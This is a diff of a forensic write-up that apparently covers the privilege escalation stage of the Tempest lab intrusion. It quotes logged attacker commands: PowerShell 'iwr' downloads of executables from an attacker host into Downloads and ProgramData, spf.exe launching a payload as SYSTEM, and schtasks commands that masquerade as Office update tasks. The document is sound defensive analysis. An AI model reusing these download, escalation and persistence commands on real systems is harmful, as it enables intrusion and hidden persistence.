@@ -1,144 +1,55 @@
-# Privilege Escalation – Reverse SOCKS Proxy Investigation
+# Stage 5 - Privilege escalation
 
-## 1. Investigation Overview
+The operator did not need a second vulnerability to move from `benimaru` to `SYSTEM`. Two downloads and one execution did it.
 
-Following the internal reconnaissance stage, the investigation revealed that the attacker established a stable shell through a Reverse SOCKS Proxy.
+## Two more fetches, both by PowerShell
 
-This development indicates that the compromised workstation was being used as an access point for remote interaction and potentially for reaching additional network resources.
+Sysmon Event ID 1 records both downloads, each as `PowerShell.EXE` with `iwr` and `-outfile`, running as `TEMPEST\benimaru` from `C:\Users\benimaru\Downloads\`:
 
-The investigation now focuses on identifying activities performed after the successful execution of the proxy tool, particularly potential privilege escalation attempts.
+```
+"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" iwr http://phishteam.xyz/02dcf07/spf.exe -outfile spf.exe
+"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" iwr http://phishteam.xyz/02dcf07/final.exe -outfile C:\ProgramData\final.exe
+```
 
-## 2. Key Findings
+The second one is the interesting choice. `spf.exe` is dropped next to the other downloads, but `final.exe` is written to `C:\ProgramData`, a directory every local user can write to and every account can execute from. A payload placed there is available to a process running as any user, which is what a local escalation needs.
 
-The collected findings established that:
+Evidence: [malicious.spf.exe.1.png](../../Evidence/06-Privilege-Escalation/malicious.spf.exe.1.png), [malicious.final.exe.2.png](../../Evidence/06-Privilege-Escalation/malicious.final.exe.2.png)
 
-- The attacker successfully executed a Reverse SOCKS Proxy tool.
-- A stable remote access channel was established.
-- The attacker maintained a low-privilege access context.
-- Subsequent network and endpoint activities require investigation to identify potential privilege escalation attempts.
+## How the escalation ran
 
-## 3. Understanding Reverse SOCKS Proxy
+The process record for `final.exe` names its parent:
 
-A SOCKS proxy allows network traffic to be forwarded through an intermediary system.
+- ParentImage: `C:\Users\benimaru\Downloads\spf.exe`
+- ParentCommandLine: `"C:\Users\benimaru\Downloads\spf.exe" -c C:\ProgramData\final.exe`
+- ParentUser: `TEMPEST\benimaru`
+- ParentProcessId: 6828
 
-In a reverse SOCKS proxy scenario, the compromised workstation establishes an outbound connection that allows the attacker to route selected network traffic through the victim machine.
+So a binary running as the compromised user was handed the path of the payload in `ProgramData` and started it. The child process then reports:
 
-This can provide the attacker with:
+- CommandLine: `"C:\ProgramData\final.exe"`
+- User: `NT AUTHORITY\SYSTEM`
+- CurrentDirectory: `C:\Windows\system32`
 
-- A persistent communication path.
-- Access to network resources reachable from the compromised workstation.
-- An opportunity to investigate internal services.
-- A potential pivot point for further intrusion activities.
+That is the escalation: the same executable, launched by `spf.exe`, runs as `SYSTEM` rather than as `benimaru`. The repository holds no hash, signature or version for `spf.exe`, so which escalation technique it uses is not recorded here. What is recorded is the shape of the result, a user-level process spawning a `SYSTEM` process.
 
-The presence of a Reverse SOCKS Proxy indicates remote access capabilities but does not independently prove privilege escalation.
+Evidence: [spf.exe.execution.4.png](../../Evidence/06-Privilege-Escalation/spf.exe.execution.4.png), [malicious.final.exe.3.png](../../Evidence/06-Privilege-Escalation/malicious.final.exe.3.png)
 
-## 4. Investigation Methodology
+## Hiding the foothold among Office tasks
 
-The investigation uses two primary data sources.
+The process list captured alongside these events shows the operator scheduling work with names that belong to Microsoft Office:
 
-### 4.1 Sysmon – Endpoint Investigation
+```
+schtasks.exe /Delete /F /tn "Microsoft\Office\Office Feature Updates"
+schtasks.exe /Delete /F /tn "Microsoft\Office\Office Feature Updates Logon"
+schtasks.exe /Create /tn "Microsoft\Office\Office Feature Updates" /XML "C:\Program...
+```
 
-Sysmon events are examined to identify activities occurring after the successful execution of the proxy tool.
+Deleting the genuine tasks and then recreating a task under the same name is masquerading. An analyst skimming a task list sees an Office maintenance job; the definition behind that name is supplied by the operator's XML file. The same column shows the account enumeration from the previous stage (`net.exe user`, `net1 localgroup`, `whoami /priv`) and `wsmprovhost.exe`, the host process for WinRM sessions.
 
-The investigation focuses on:
+Evidence: [malicious.final.exe.2.png](../../Evidence/06-Privilege-Escalation/malicious.final.exe.2.png)
 
-- Newly created processes.
-- Parent-child process relationships.
-- Process command-line arguments.
-- Suspicious executable paths.
-- Unexpected process execution contexts.
-- Activities potentially associated with privilege escalation.
+## What this does not show
 
-Process Creation events (Event ID 1) are particularly important for reconstructing the execution sequence.
-
-### 4.2 Packet Capture – Network Investigation
-
-The packet capture is examined to identify network activities following the establishment of the proxy connection.
-
-The investigation focuses on:
-
-- Connections associated with the proxy tool.
-- Communication patterns after proxy execution.
-- Connections to internal network resources.
-- Unusual network destinations.
-- Traffic potentially associated with exploitation attempts.
-
-## 5. Privilege Escalation Investigation
-
-Since the attacker initially maintained low-privilege access, the next objective is to determine whether additional actions were performed to obtain higher privileges.
-
-Potential areas of investigation include:
-
-- Exploitation of vulnerable services.
-- Abuse of misconfigured permissions.
-- Suspicious process execution.
-- Unauthorized account or group modifications.
-- Execution of processes under elevated security contexts.
-
-All suspected techniques must be validated against the collected endpoint and network evidence.
-
-## 6. Endpoint and Network Correlation
-
-To reconstruct this stage:
-
-1. Identify the timestamp of the proxy tool execution.
-2. Establish the relevant process identifiers.
-3. Review subsequent Sysmon Process Creation events.
-4. Investigate suspicious processes and their parent processes.
-5. Examine network activity occurring during the same timeframe.
-6. Correlate endpoint events with packet-level evidence.
-7. Determine whether an actual privilege escalation occurred.
-
-## 7. Investigation Significance
-
-The establishment of a Reverse SOCKS Proxy represents an important development in the attack chain.
-
-It demonstrates that the attacker achieved a stable remote access mechanism and potentially gained the ability to use the compromised workstation as a network pivot.
-
-Investigating subsequent endpoint and network events is essential to determine whether this access was used for privilege escalation or additional malicious activities.
-
-## 8. Investigation Status
-
-**Confirmed Findings:**
-- Successful execution of a Reverse SOCKS Proxy tool.
-- Establishment of a stable remote access channel.
-- Initial low-privilege access context.
-
-**Pending Analysis:**
-- Exact proxy tool identification.
-- Proxy execution timestamp.
-- Subsequent process execution.
-- Potential privilege escalation technique.
-- Evidence of elevated privileges.
-- Related network connections.
-
-**Status:** Reverse SOCKS Proxy Identified – Privilege Escalation Investigation in Progress.
-
-## 7. Evidence and Visual Analysis
-
-The following screenshots document executable-related activity investigated during the privilege escalation phase.
-
-### 7.1 Malicious Final Executable – Evidence 1
-![Malicious Final Executable 1](../../Evidence/06-Privilege-Escalation/malicious.final.exe.2.png)
-
-### 7.2 Malicious Final Executable – Evidence 2
-![Malicious Final Executable 2](../../Evidence/06-Privilege-Escalation/malicious.final.exe.3.png)
-
-### 7.3 SPF Executable – Evidence
-![SPF Executable](../../Evidence/06-Privilege-Escalation/malicious.spf.exe.1.png)
-
-### 7.4 SPF Executable Execution
-![SPF Executable Execution](../../Evidence/06-Privilege-Escalation/spf.exe.execution.4.png)
-
-## 8. Evidence Correlation
-
-These screenshots support the investigation of executable-related activity during this phase.
-
-The analysis should correlate:
-- Executable names and file paths.
-- Process creation events.
-- Parent and child process relationships.
-- Execution timestamps.
-- User context and privilege level.
-
-Executable names alone do not confirm privilege escalation. The actual process details and security context must support any conclusion.
+- Which vulnerability or technique `spf.exe` uses. No sample, hash or vendor advisory is held in this repository.
+- The exact time `final.exe` started as `SYSTEM`; that field was not captured in the cell shown.
+- The content of the scheduled task's XML definition, which is truncated in the screenshot.
